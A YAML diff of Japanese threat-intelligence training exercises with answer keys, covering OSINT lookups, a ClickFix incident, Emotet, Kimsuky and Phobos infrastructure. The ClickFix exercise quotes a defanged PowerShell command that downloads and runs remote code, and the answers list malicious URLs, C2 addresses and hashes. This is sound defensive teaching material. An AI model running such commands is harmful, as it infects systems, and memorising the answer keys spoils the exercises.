+    slide_anchor: チャレンジ8-2 - Blackbird
+    minutes: 10
+    mode: form
+    context: |
+      以下のアカウントを調査してください。
+      [調査対象]
+      No_Name057_16
+      $ python blackbird.py --username No_Name057_16 --csv
+    note: 解答 md は旧調査対象（BossNaffy8334）の値。q1 は講座前に確認して記入。q2・q3 も同じ攻撃者グループを想定した値のため要確認
+    questions:
+      - id: q1
+        type: short
+        prompt: 表示されたサイト数を解答してください
+        answer: 講座前に確認して記入
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: SNS アカウントを確認して、攻撃者グループ名を解答してください
+        answer: NoName057(16)
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: long
+        prompt: 当該攻撃者グループが使用する「2.」で確認した SNS アカウント以外の SNS の URL を解答してください
+        answer: Telegram のチャンネル（旧解答例：https://t.me/+vSkSs5YnVwsxM）
+        auto_grade: false
+        volatile: true
+
+  # =========================== 4. 実践ハンズオン ===========================
+  - id: ho1
+    kind: handson
+    title: ハンズオン1：自社の調査
+    chapter: "4"
+    slide_anchor: ハンズオン1：自社の調査
+    minutes: 30
+    mode: form
+    context: |
+      自組織又は子会社が運用する Web サイトが脅威にさらされていないか把握したい。
+      意図しないページやファイルの公開、不要サービスの稼働等の有無など、各種ツールを使用して現在の状況を確認してください。
+      [調査対象]
+      自組織のネットワークリソース（ドメイン、IP アドレス）
+      [調査項目]
+      Q1. 意図しない Web ページの公開の有無
+      Q2. 意図しないファイルの公開の有無（例：社外秘ドキュメントや公開の必要のないファイルの公開等）
+      Q3. 意図しないサービスの稼働の有無
+      Q4. 管理されていない（又は確認が必要な）サブドメインの有無
+      Q5. 過去 Web サイトが検知した経緯等がないか確認
+      ※ このフォームには自社の調査結果そのもの（ドメイン名、IP アドレス、URL、ファイル名、発見した問題の内容など）は入力しないでください。
+      　 使った方法と調査の観点、気づいた点だけを、自社が特定されない書き方で入力してください。調査結果は社内の手順に沿って扱ってください。
+    note: |
+      TLP の考え方から、自社の調査結果そのものはフォームに入力させない方針。設問は調査方法・観点・気づき・対策の提案に限る。
+      結果を確認したい場合は口頭や個別のやり取りにとどめ、フォームのデータに残さない。
+    questions:
+      - id: q1
+        type: long
+        prompt: Q1. 意図しない Web ページの公開を確認するために使った方法（検索クエリ・ツール）と、確認の観点を書いてください
+        answer: Google 検索（例：site:ドメイン intitle:"Index of /"、site:ドメイン intitle:"login||ログイン"）
+        auto_grade: false
+      - id: q2
+        type: long
+        prompt: Q2. 意図しないファイルの公開を確認するために使った方法（検索クエリ・ツール）と、確認の観点を書いてください
+        answer: Google 検索（例：site:ドメイン filetype:doc、site:ドメイン filetype:pdf 社外秘）
+        auto_grade: false
+      - id: q3
+        type: long
+        prompt: Q3. 意図しないサービスの稼働を確認するために使った方法（ツール）と、確認の観点を書いてください
+        answer: Shodan による IP アドレス検索（RDP など、外部に公開する必要のないサービスが稼働していないか）
+        auto_grade: false
+      - id: q4
+        type: long
+        prompt: Q4. 管理されていない（又は確認が必要な）サブドメインを確認するために使った方法（ツール）と、確認の観点を書いてください
+        answer: VirusTotal、SecurityTrails、DNSdumpster、crt.sh の検索結果（管理部門が把握していないサブドメインや、使われなくなったサブドメインがないか）
+        auto_grade: false
+      - id: q5
+        type: long
+        prompt: Q5. 過去に Web サイトが検知された経緯を確認するために使った方法（ツール）と、確認の観点を書いてください
+        answer: VirusTotal によるドメイン検索（検知履歴、関連する通信・ファイル）
+        auto_grade: false
+      - id: q6
+        type: long
+        prompt: 調査で気づいた点と、社内に提案したい対策を書いてください（自社が特定される情報は書かない）
+        auto_grade: false
+        explanation: 例：定期的に同じ観点で確認する仕組み、不要なページ・ファイル・サービスの公開停止、サブドメインの棚卸しと DNS レコードの削除
+
+  - id: ho2
+    kind: handson
+    title: ハンズオン2：ClickFix の調査
+    chapter: "4"
+    slide_anchor: ハンズオン2：ClickFixの調査
+    minutes: 30
+    mode: form
+    context: |
+      組織内のユーザから、Web サイトを閲覧中に意図しないソフトウェアのアップデートを促す画面が表示され、その指示に従い操作を行ってしまったとの報告がありました。
+      当該サイトを調査して、同一の被害が発生しないよう対策を行うための情報を収集してください。
+      [当該サイトでクリップボードにコピーされたコード（BASE64 復号後）]
+      powershell -wind mi $r='dow yourfi';.'iex'(&($r[9]+$r[2]+$r[7]) hxxps://kjarz[.]com/j.txt).Content
+      [調査対象]
+      kjarz[.]com
+      ※ 調査時は [] を削除してください
+    note: |
+      元ネタ：https://x.com/DarkAtlasSquad/status/1990813813176766530
+      Triage：https://tria.ge/251203-w25q6askfs/behavioral1
+      スライドには BASE64 のままのコード（powershell -wind mi -Enc ...）も掲載されている
+    questions:
+      - id: q1
+        type: short
+        prompt: Q1. 対象ドメインが登録された日時を確認してください
+        answer: 2025/11/24
+        auto_grade: false
+        explanation: 参考：Whoxy（https://www.whoxy.com/kjarz.com）
+      - id: q2
+        type: short
+        prompt: Q2. 対象ドメインに割り当てられた IP アドレスを確認してください（2025年）
+        answer: 88.214.50[.]121
+        auto_grade: false
+        volatile: true
+        explanation: 参考：VirusTotal の Relations
+      - id: q3
+        type: short
+        prompt: Q3. 対象ドメインに発行された SSL/TLS 証明書の有効期間を確認してください
+        answer: 2025-11-24 11:13:01 〜 2026-02-22 11:13:00（UTC）
+        auto_grade: false
+        volatile: true
+      - id: q4
+        type: short
+        prompt: Q4. サイトにアクセスした時にコピーされたコードからアクセスした可能性があるファイルのハッシュ値を確認してください
+        placeholder: SHA-256
+        answer: 086d9294348d95feb9f740db515f9708d2ab76cfa15815b7c7f79122932900de
+        auto_grade: true
+        explanation: j.txt の SHA-256。VirusTotal で確認できる
+      - id: q5
+        type: short
+        prompt: Q5. Q4 のファイルが実行された場合にアクセスする可能性がある URL を解答してください
+        answer: hxxps://kjarz[.]com/BMUAUFKZ.msi
+        accept: ["https://kjarz.com/BMUAUFKZ.msi"]
+        auto_grade: true
+      - id: q6
+        type: long
+        prompt: Q6. Q5 のファイルのハッシュ値と、実行時に接続する可能性がある IP アドレスとポート番号（正規サービスを除く）を解答してください
+        answer: ハッシュ値：8986d305ceed84c8dbc430ae7caf31b645f22fe5c4c29bca869eaee9abc46585 ／ 通信先：212.11.64[.]95:56001
+        auto_grade: false
+
+  - id: ho3
+    kind: handson
+    title: ハンズオン3：不審メールによる感染
+    chapter: "4"
+    slide_anchor: ハンズオン3：不審メールによる感染
+    minutes: 25
+    mode: form
+    context: |
+      外部からの不審メールを複数人が受信し、一部のユーザが添付ファイルを実行してしまったようだ。
+      受信者の一人から不審メールを転送してもらいファイルのハッシュ値を確認することができたので、本情報を使用して対策を行うため、各項目の調査をしてほしい。
+      [調査対象]
+      eb72147f7d26d3d1fb02554cdc060759
+    note: Triage：https://tria.ge/230309-bzkb8aaa65
+    questions:
+      - id: q1
+        type: single
+        prompt: Q1. 対象ファイルは不審ですか？
+        options: {A: 不審である, B: 不審ではない}
+        answer: A
+        auto_grade: true
+      - id: q2
+        type: long
+        prompt: Q2. 対象ファイルを不審と判断した理由を教えてください
+        answer: VirusTotal で 35社（58件中）の製品が検知している。Triage で Emotet のファイルと判断されている
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: long
+        prompt: Q3. 対象ファイルの通信先および取得したファイル名を特定してください
+        answer: URL：hxxp://www.dnautik[.]com/wp-includes/UmAJjAP/?023553&c=1 ／ ファイル名：BTl65lT.zip
+        auto_grade: false
+      - id: q4
+        type: single
+        prompt: Q4. 対象ファイルは表示しただけで感染しますか？
+        options: {A: 感染する, B: 感染しない}
+        answer: B
+        auto_grade: true
+        explanation: 本ファイルにはマクロが埋め込まれており、マクロを実行した場合に感染することがある（参考：https://tria.ge/230309-bzkb8aaa65/static1）
+      - id: q5
+        type: long
+        prompt: Q5. 対象ファイルが動作した際の挙動（ファイルの作成、プロセスの起動等）を調査してください
+        answer: |
+          1. "C:\Windows\System32\regsvr32.exe" /s "C:\Users\Admin\AppData\Local\Temp\013546.tmp" が起動される
+          2. "C:\Windows\system32\regsvr32.exe" "C:\Windows\system32\MimyiGFA\eZaVRxrOmRenRvl.dll" が起動される
+        auto_grade: false
+      - id: q6
+        type: long
+        prompt: Q6. ファイルダウンロード先の不正通信先の特徴を調査してください
+        answer: IP アドレスとポート番号（80／443／8080 など）を直接指定して通信を行う
+        auto_grade: false
+
+  - id: ho4
+    kind: handson
+    title: ハンズオン4：メールアドレスの調査
+    chapter: "4"
+    slide_anchor: ハンズオン4：メールアドレスの調査
+    minutes: 30
+    mode: form
+    context: |
+      攻撃者が使用していたと思われるメールアドレスを入手した。メールアドレスを元に攻撃者により悪用されたと考えられるドメインや IP アドレスの調査を行い、ブロックすべき対象の洗い出しを行ってほしい。
+      [調査対象]
+      ethdbnsnmskndjad55[@]protonmail.com
+      参考事案（Salt Typhoon）：https://dti.domaintools.com/inside-salt-typhoon-chinas-state-corporate-advanced-persistent-threat/
+    note: 解答は解答 md の「ハンズオン 7」（md の「ハンズオン4」は APT10 を扱う旧版で、スライドにはない）
+    questions:
+      - id: q1
+        type: long
+        prompt: Q1. 対象のメールアドレスを使用して登録されたドメインを確認してください
+        answer: chekoodver[.]com、fessionalwork[.]com、togetheroffway[.]com、gesturefavour[.]com、troublendsef[.]com
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: long
+        prompt: Q2. Q1 の各ドメインを攻撃者が保有していたと思われる時期を確認してください
+        answer: chekoodver：2025/11/10 ／ fessionalwork：2024/04/03 ／ togetheroffway：2024/04/03 ／ gesturefavour：2024/02/23 ／ troublendsef：2024/02/17
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: long
+        prompt: Q3. Q2 の時期に割当が確認できる IP アドレスを確認してください
+        answer: |
+          chekoodver：75.2.103[.]23（Amazon.com, Inc.）
+          fessionalwork・togetheroffway：209.99.40[.]222（SWITCH, LTD）
+          gesturefavour：193.239.84[.]207（M247 Europe SRL）
+          troublendsef：193.239.84[.]207（M247 Europe SRL）、209.99.40[.]222（SWITCH, LTD）
+        auto_grade: false
+        volatile: true
+      - id: q4
+        type: long
+        prompt: Q4. Q2 のドメインのうちサブドメインが存在するドメインと、攻撃者が保有していた時期に割り当てられていた IP アドレスを確認してください
+        answer: |
+          ww7.fessionalwork[.]com：199.59.243[.]228（2025-12-02 以降のデータ）
+          entelpcs.gesturefavour[.]com：72.52.178[.]23（2025-04-14 以降のデータ）
+          shop.troublendsef[.]com：27.254.164[.]205
+        auto_grade: false
+        volatile: true
+      - id: q5
+        type: long
+        prompt: Q5. 確認した各 IP アドレスで稼働するポートを確認してください
+        answer: 75.2.103[.]23：80/TCP、443/TCP ／ 209.99.40[.]222：情報なし ／ 193.239.84[.]207：情報なし ／ 27.254.164[.]205：22/TCP
+        auto_grade: false
+        volatile: true
+
+  - id: ho5
+    kind: handson
+    title: ハンズオン5：インシデント情報の活用
+    chapter: "4"
+    slide_anchor: ハンズオン５：インシデント情報の活用
+    minutes: 30
+    mode: form
+    context: |
+      日本国内の組織もターゲットにした攻撃者グループのサイバー攻撃に関するレポートを入手した。
+      レポートから攻撃者の目的やターゲット、インフラ等を確認し、自組織が影響を受けるか確認したい。各調査項目の確認を行い、自社への影響の判断をするための情報を作成してほしい。
+      [調査対象]
+      Kimsuky によるリモート管理ツールを悪用したサイバー攻撃に関する調査レポート
+      https://www.enki.co.kr/en/media-center/blog/inside-kimsuky-s-abuse-of-legitimate-remote-control-tools-across-northeast-asia
+    questions:
+      - id: q1
+        type: long
+        prompt: Q1. 本攻撃者グループが関連する地域及び攻撃対象とする地域及び攻撃発生時期を確認してください
+        answer: 攻撃者の由来する地域：北朝鮮（DPRK）／攻撃対象：日本、韓国／攻撃発生時期：2026年上半期
+        auto_grade: false
+        explanation: 攻撃発生時期は解答 md の記載。講座前にレポートで確認する
+      - id: q2
+        type: long
+        prompt: Q2. 日本を対象とした攻撃時に悪用されたファイル名とハッシュ値を確認してください（アーカイブを除く）
+        answer: ファイル名：習氏は何をしに平壌に行ったのか.lnk ／ ハッシュ値：cac69a696fc155717dabe641f22db0c9（MD5）
+        auto_grade: false
+      - id: q3
+        type: long
+        prompt: Q3. Q2 で回答したファイルを実行した場合の通信先を確認してください
+        answer: hxxp://103.77.242[.]187/JINF.pdf ／ hxxp://103.77.242[.]187/logo.png
+        auto_grade: false
+      - id: q4
+        type: long
+        prompt: Q4. Q3 で確認した通信先 IP アドレスに通信を行う、他の日本をターゲットとしたと思われるファイルのファイル名とハッシュ値を解答してください（アーカイブを除く）
+        answer: ファイル名：新段階に入った日印の戦略的関係.pdf.lnk ／ ハッシュ値：44dc1939dcaea681f5c39ed6f5f81a80ca5f59e72be7f938ac3afe5adb484042
+        auto_grade: false
+        volatile: true
+      - id: q5
+        type: long
+        prompt: Q5. 調査レポート内で当該セキュリティ事業者が確認した不正通信先の IP アドレス及び割当地域を確認してください（Q3 で確認した内容を含む）
+        answer: 103.77.242[.]187（VN）、160.187.147[.]119（VN）、84.247.145[.]65（DE）、210.183.177[.]217（KR）、103.249.117[.]183（VN）
+        auto_grade: false
+      - id: q6
+        type: long
+        prompt: Q6. 上記調査状況を踏まえ、対応方針を検討してください
+        auto_grade: false
+        explanation: |
+          例）通信先：当該通信先への通信が発生していないかプロキシサーバのログで調査し、業務影響がなければブラックリストに追加する
+          ファイル：資産管理ソフトウェアや EDR で対象ファイルのハッシュ値が組織内端末に存在しないか確認し、EPP/EDR の検知対象に追加する
+
+  - id: ho6
+    kind: handson
+    title: ハンズオン6：ランサムウェア攻撃者の追跡
+    chapter: "4"
+    slide_anchor: ハンズオン6：ランサムウェア攻撃者の追跡
+    minutes: 30
+    mode: form
+    context: |
+      ランサムウェア攻撃者のマルウェアやインフラ等の分析情報が掲載されたレポートが公開された。
+      レポートから攻撃者の使用するインフラ等を洗い出し、攻撃者の攻撃手口を把握して対策について検討したい。各調査項目の確認を行い、攻撃の有無を判断をするための情報を作成してほしい。
+      [調査対象]
+      Phobos Ransomware
+      https://www.cisa.gov/news-events/cybersecurity-advisories/aa24-060a
+      https://www.cisa.gov/sites/default/files/2024-02/aa24-060a-stopransomware-phobos-ransomware_1.pdf
+    note: 参考：https://medium.com/@Intel_Ops/phobos-ransomware-analysing-associated-infrastructure-used-by-8base-646560302a8d
+    questions:
+      - id: q1
+        type: short
+        prompt: Q1. 対象のランサムウェア攻撃者の攻撃開始時期について確認してください
+        answer: 2019年5月
+        accept: [2019年05月, 2019/05, 2019/5, 2019-05]
+        auto_grade: true
+      - id: q2
+        type: long
+        prompt: Q2. 関連ドメインの作成日を確認してください
+        answer: adstat477d[.]xyz、demstat577d[.]xyz、serverxlogs21[.]xyz：いずれも 2023年7月12日
+        auto_grade: false
+      - id: q3
+        type: long
+        prompt: Q3. 関連ドメインに割り当てられていた IP アドレスを確認してください（2023年当時）
+        answer: adstat477d[.]xyz：45.138.48[.]20 ／ demstat577d[.]xyz：45.131.66[.]34 ／ serverxlogs21[.]xyz：45.131.66[.]120
+        auto_grade: false
+        volatile: true
+      - id: q4
+        type: long
+        prompt: Q4. 各 IP アドレスに割り当てられていたドメインのうち、攻撃に関連があると思われるドメインを確認してください
+        answer: |
+          45.138.48[.]20：adstat277xm、adstat477d、xemtex534、kmsox815、moplex355、mentran450（いずれも .xyz）
+          45.131.66[.]34：kmstat355mx、demstat577d、demstat377xm（いずれも .xyz）
+          45.131.66[.]120：servermlogs27、blogxstat38、serverxlogs21、dexblog45（いずれも .xyz）
+        auto_grade: false
+        volatile: true
+      - id: q5
+        type: long
+        prompt: Q5. 通信先ドメインや関連 IP アドレスの特徴を記載してください
+        answer: .xyz ドメインを好んで使用する。DeninServerHost のネットワーク（45.138.48.0/23、45.89.124.0/23）を使用
+        auto_grade: false
+      - id: q6
+        type: long
+        prompt: Q6. 攻撃者が使用している電子メールのサービス種別を確認してください
+        answer: |
+          protonmail.com・tuta.io（tutanota.com、keemail.me）・msgsafe.io：E2EE の暗号化電子メールサービス
+          onionmail.org・countermail.com：Tor を使用した暗号化電子メールサービス
+          outlook.com・aol.com・gmx.com：大手のフリーメールサービス
+          cock.li：寄付で運営されるメールサービス
+          fobos.one・techie.com・inboxhub.net：独自のメールサービスの可能性
+        auto_grade: false
